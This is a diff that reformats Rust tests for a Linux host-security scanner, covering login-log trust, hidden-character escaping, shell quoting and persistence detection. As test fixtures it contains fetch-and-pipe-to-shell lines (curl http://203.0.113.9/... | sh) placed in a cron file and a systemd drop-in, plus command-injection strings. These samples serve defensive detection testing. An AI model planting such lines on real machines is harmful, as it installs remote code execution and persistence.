@@ -16,7 +16,17 @@ use std::path::Path;
 use std::process::Command;
 
 fn entry(tag: &str, uid: u32, exe: &str, unit: &str) -> Entry {
-    Entry { time: 1_767_000_000_000_000, host: "h".into(), tag: tag.into(), pid: "7".into(), message: "Accepted password for root from 203.0.113.9 port 22 ssh2".into(), uid: Some(uid), exe: exe.into(), unit: unit.into(), ..Entry::default() }
+    Entry {
+        time: 1_767_000_000_000_000,
+        host: "h".into(),
+        tag: tag.into(),
+        pid: "7".into(),
+        message: "Accepted password for root from 203.0.113.9 port 22 ssh2".into(),
+        uid: Some(uid),
+        exe: exe.into(),
+        unit: unit.into(),
+        ..Entry::default()
+    }
 }
 
 #[test]
@@ -38,13 +48,20 @@ fn only_the_programs_that_log_logins_are_believed() {
     assert!(from_real_source(&entry("polkitd", 990, "/usr/lib/polkit-1/polkitd", "polkit.service")));
     assert!(!from_real_source(&entry("polkitd", 1000, "/usr/lib/polkit-1/polkitd", "user@1000.service")));
     let locker = format!("/usr/lib/{}-linux-gnu/libexec/kscreenlocker_greet", std::env::consts::ARCH);
-    assert!(from_real_source(&entry("kscreenlocker_greet", 1000, "/usr/lib/x86_64-linux-gnu/libexec/kscreenlocker_greet", "")));
+    assert!(from_real_source(&entry(
+        "kscreenlocker_greet",
+        1000,
+        "/usr/lib/x86_64-linux-gnu/libexec/kscreenlocker_greet",
+        ""
+    )));
     assert!(!from_real_source(&entry("sshd", 1000, &locker, "")));
     assert!(!from_real_source(&entry("swaylock", 1000, "/home/anna/swaylock", "")));
     assert!(!from_real_source(&entry("kscreenlocker_greet", 1000, "/usr/lib/a/b/libexec/kscreenlocker_greet", "")));
     // each group is asked for by the journal's own fields, so a flood cannot push it out
     let asked = queries();
-    assert!(asked.iter().all(|(_, m)| m.iter().any(|x| x.starts_with("_UID=") || x.starts_with("_EXE=") || x.starts_with("_SYSTEMD_UNIT="))));
+    assert!(asked.iter().all(|(_, m)| m
+        .iter()
+        .any(|x| x.starts_with("_UID=") || x.starts_with("_EXE=") || x.starts_with("_SYSTEMD_UNIT="))));
     assert!(asked.iter().any(|(_, m)| m.contains(&format!("_EXE={locker}"))));
 }
 
@@ -56,7 +73,8 @@ fn journal_entries_become_log_lines() {
     assert_eq!(event.kind, Kind::SshAccepted { method: "publickey".into() });
     assert_eq!((event.user.as_str(), event.source.as_str()), ("anna", "192.0.2.4"));
     // text that is not printable comes as bytes; several lines stay one message
-    let json = r#"{"__REALTIME_TIMESTAMP":"1767000000000000","SYSLOG_IDENTIFIER":"sudo","MESSAGE":[97,10,98],"_UID":"1000"}"#;
+    let json =
+        r#"{"__REALTIME_TIMESTAMP":"1767000000000000","SYSLOG_IDENTIFIER":"sudo","MESSAGE":[97,10,98],"_UID":"1000"}"#;
     let line = to_line(&parse_entry(json).expect("entry"));
     assert!(line.ends_with("sudo: a b"), "{line}");
     // lines from the wrong program are shown, and never raise an alarm
@@ -81,7 +99,11 @@ fn scan(root: &Path, module: ModuleId) -> Report {
 #[test]
 fn findings_from_auth_log_say_they_can_be_forged() {
     let dir = tempfile::tempdir().expect("tempdir");
-    write(dir.path(), "/var/log/auth.log", "2026-01-02T10:00:00+01:00 h sshd-session[1]: Accepted password for root from 203.0.113.9 port 22 ssh2\n");
+    write(
+        dir.path(),
+        "/var/log/auth.log",
+        "2026-01-02T10:00:00+01:00 h sshd-session[1]: Accepted password for root from 203.0.113.9 port 22 ssh2\n",
+    );
     let report = scan(dir.path(), ModuleId::AuthLogs);
     assert!(!report.findings.is_empty());
     assert!(report.findings.iter().all(|f| f.description.contains("may be forged")), "{:?}", report.findings);
@@ -98,7 +120,12 @@ fn hidden_characters_are_written_out_everywhere_a_person_reads() {
     assert_eq!(display::text("one\r\ntwo\tthree\r"), "one\ntwo\tthree\\r");
     assert_eq!(display::line("Räksmörgås 🙂"), "Räksmörgås 🙂");
     let mut report = Report { hostname: SLY.into(), notes: vec![SLY.into()], ..Report::default() };
-    report.findings.push(Finding::new(Severity::High, "m", "R", SLY).evidence(format!("{SLY}\nsecond")).description(SLY).verify(scanner::verify::Verify::cmd("cat").arg(SLY)));
+    report.findings.push(
+        Finding::new(Severity::High, "m", "R", SLY)
+            .evidence(format!("{SLY}\nsecond"))
+            .description(SLY)
+            .verify(scanner::verify::Verify::cmd("cat").arg(SLY)),
+    );
     report.finalize();
     for shown in [report.to_text(false), report.to_html(), report.summary_line()] {
         assert!(clean(&shown), "{shown:?}");
@@ -114,13 +141,25 @@ fn hidden_characters_are_written_out_everywhere_a_person_reads() {
     write(dir.path(), "/etc/cron.d/job", "* * * * * root curl http://203.0.113.9/\u{1b}[2K | sh\n");
     let report = scan(dir.path(), ModuleId::Persistence);
     assert!(report.has_rule("PERS-CRON-CMD"));
-    assert!(report.findings.iter().all(|f| clean(&f.title) && clean(&f.evidence) && f.verify.iter().all(|v| clean(v) && !v.contains('\n'))));
+    assert!(report
+        .findings
+        .iter()
+        .all(|f| clean(&f.title) && clean(&f.evidence) && f.verify.iter().all(|v| clean(v) && !v.contains('\n'))));
 }
 
 #[test]
 fn quoted_names_reach_the_shell_as_they_are_and_run_nothing() {
     // harmless stand-ins for a command smuggled into a name
-    let names = ["';echo INJECTED;'", "a\\';echo INJECTED;'", "back\\slash\\", "$(echo INJECTED) `echo INJECTED`", "with space!", "", "x\u{1b}[201~\necho INJECTED", "it's\u{202e}!\\"];
+    let names = [
+        "';echo INJECTED;'",
+        "a\\';echo INJECTED;'",
+        "back\\slash\\",
+        "$(echo INJECTED) `echo INJECTED`",
+        "with space!",
+        "",
+        "x\u{1b}[201~\necho INJECTED",
+        "it's\u{202e}!\\",
+    ];
     for name in names {
         let quoted = shq(name);
         assert!(!quoted.chars().any(display::is_hidden), "{quoted:?}");
@@ -141,22 +180,48 @@ fn quoted_names_reach_the_shell_as_they_are_and_run_nothing() {
 }
 
 fn listener(port: u16, process: &str, exe: &str) -> Connection {
-    Connection { proto: "udp".into(), local_addr: "0.0.0.0".into(), local_port: port, remote_addr: String::new(), remote_port: 0, state: "LISTEN".into(), listening: true, uid: 1000, inode: 0, pid: Some(1), process: Some(process.into()), exe: Some(exe.into()), cmdline: None }
+    Connection {
+        proto: "udp".into(),
+        local_addr: "0.0.0.0".into(),
+        local_port: port,
+        remote_addr: String::new(),
+        remote_port: 0,
+        state: "LISTEN".into(),
+        listening: true,
+        uid: 1000,
+        inode: 0,
+        pid: Some(1),
+        process: Some(process.into()),
+        exe: Some(exe.into()),
+        cmdline: None,
+    }
 }
 
 fn with_listeners(list: Vec<Connection>) -> Report {
-    Report { modules: vec!["net_proc".into()], inventory: Inventory { connections: list, ..Inventory::default() }, ..Report::default() }
+    Report {
+        modules: vec!["net_proc".into()],
+        inventory: Inventory { connections: list, ..Inventory::default() },
+        ..Report::default()
+    }
 }
 
 #[test]
 fn a_program_is_known_by_its_path_not_its_name() {
     let real = "/usr/bin/kdeconnectd";
     let then = Baseline::from_report(&with_listeners(vec![listener(40000, "kdeconnectd", real)]));
-    assert_eq!(then.listeners, [ListenerKey { proto: "udp".into(), port: 40000, process: "kdeconnectd".into(), exe: real.into() }]);
-    let new_ports = |base: &Baseline, now: Connection| baseline::compare(base, &with_listeners(vec![now]).inventory, &["net_proc".into()]).0;
+    assert_eq!(
+        then.listeners,
+        [ListenerKey { proto: "udp".into(), port: 40000, process: "kdeconnectd".into(), exe: real.into() }]
+    );
+    let new_ports = |base: &Baseline, now: Connection| {
+        baseline::compare(base, &with_listeners(vec![now]).inventory, &["net_proc".into()]).0
+    };
     // the real program on another random port
     assert!(new_ports(&then, listener(41000, "kdeconnectd", real)).is_empty());
-    assert!(new_ports(&then, listener(41000, "kdeconnectd", "/usr/bin/kdeconnectd (deleted)")).is_empty(), "upgraded while running");
+    assert!(
+        new_ports(&then, listener(41000, "kdeconnectd", "/usr/bin/kdeconnectd (deleted)")).is_empty(),
+        "upgraded while running"
+    );
     // a back door of the same name
     let found = new_ports(&then, listener(41000, "kdeconnectd", "/home/anna/.cache/kdeconnectd"));
     assert_eq!(found.len(), 1);
@@ -178,7 +243,14 @@ fn a_program_is_known_by_its_path_not_its_name() {
 fn a_clean_root_scan_gives_older_baselines_the_program_paths() {
     let dir = tempfile::tempdir().expect("tempdir");
     let path = dir.path().join("baseline.json");
-    let report = Report { scan_root: "/".into(), running_as_root: true, ..with_listeners(vec![listener(1716, "kdeconnectd", "/usr/bin/kdeconnectd"), listener(8000, "tool", "/home/anna/tool")]) };
+    let report = Report {
+        scan_root: "/".into(),
+        running_as_root: true,
+        ..with_listeners(vec![
+            listener(1716, "kdeconnectd", "/usr/bin/kdeconnectd"),
+            listener(8000, "tool", "/home/anna/tool"),
+        ])
+    };
     let mut old = Baseline::from_report(&report);
     old.listeners.iter_mut().for_each(|l| l.exe = String::new());
     old.save(&path).expect("save");
@@ -207,20 +279,41 @@ fn services_in_every_folder_systemd_reads() {
     for unit in units {
         write(root, unit, bad);
     }
-    write(root, "/home/anna/.config/systemd/user.control/dbus.service.d/50-x.conf", "[Service]\nExecStartPre=/bin/sh -c 'curl http://203.0.113.9/y | sh'\n");
+    write(
+        root,
+        "/home/anna/.config/systemd/user.control/dbus.service.d/50-x.conf",
+        "[Service]\nExecStartPre=/bin/sh -c 'curl http://203.0.113.9/y | sh'\n",
+    );
     // a service linked in until logout
     write(root, "/home/anna/.cache/linked.service", "[Service]\nExecStart=/usr/bin/true\n");
-    std::os::unix::fs::symlink("/home/anna/.cache/linked.service", root.join("run/user/1000/systemd/user/linked.service")).expect("link");
+    std::os::unix::fs::symlink(
+        "/home/anna/.cache/linked.service",
+        root.join("run/user/1000/systemd/user/linked.service"),
+    )
+    .expect("link");
     let report = scan(root, ModuleId::Persistence);
     let reported = |name: &str| report.findings.iter().any(|f| f.title.contains(name));
     for unit in units {
         let name = unit.rsplit('/').next().expect("name");
-        assert!(report.findings.iter().any(|f| f.rule == "PERS-SYSTEMD-EXEC" && f.title.ends_with(name)), "{name}: {:?}", report.findings.iter().map(|f| &f.title).collect::<Vec<_>>());
+        assert!(
+            report.findings.iter().any(|f| f.rule == "PERS-SYSTEMD-EXEC" && f.title.ends_with(name)),
+            "{name}: {:?}",
+            report.findings.iter().map(|f| &f.title).collect::<Vec<_>>()
+        );
     }
-    assert!(report.findings.iter().any(|f| f.rule == "PERS-SYSTEMD-DROPIN" && f.evidence.contains("user.control/dbus.service.d")));
+    assert!(report
+        .findings
+        .iter()
+        .any(|f| f.rule == "PERS-SYSTEMD-DROPIN" && f.evidence.contains("user.control/dbus.service.d")));
     assert!(reported("until logout: linked.service"));
     // what is gone after logout stays out of the baseline; the rest goes in
     let files = &report.inventory.persistence_files;
-    assert!(!files.keys().any(|f| f.starts_with("/run/user/") || f.starts_with("/run/systemd/system.control")), "{files:?}");
-    assert!(files.contains_key("/etc/xdg/systemd/user/xdg.service") && files.contains_key("/etc/systemd/system.control/control.service"));
+    assert!(
+        !files.keys().any(|f| f.starts_with("/run/user/") || f.starts_with("/run/systemd/system.control")),
+        "{files:?}"
+    );
+    assert!(
+        files.contains_key("/etc/xdg/systemd/user/xdg.service")
+            && files.contains_key("/etc/systemd/system.control/control.service")
+    );
 }
